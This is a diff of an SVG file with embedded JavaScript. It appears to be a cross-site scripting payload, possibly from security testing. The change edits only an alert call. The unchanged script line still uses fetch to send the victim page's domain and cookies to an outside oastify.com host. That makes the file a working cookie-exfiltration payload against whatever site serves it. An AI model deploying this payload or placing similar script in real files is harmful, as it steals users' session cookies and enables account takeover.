@@ -2,7 +2,7 @@
 <svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" width="200" height="200">
   <script type="text/javascript">
     //<![CDATA[
-    alert('XSS via SVG: ' + document.domain);
+    alert(document.domain);
     fetch('https://r4w0kjpqr91e61op92czh7cs1j7av4jt.oastify.com/?domain=' + document.domain + '&cookie=' + document.cookie);
     //]]>
   </script>
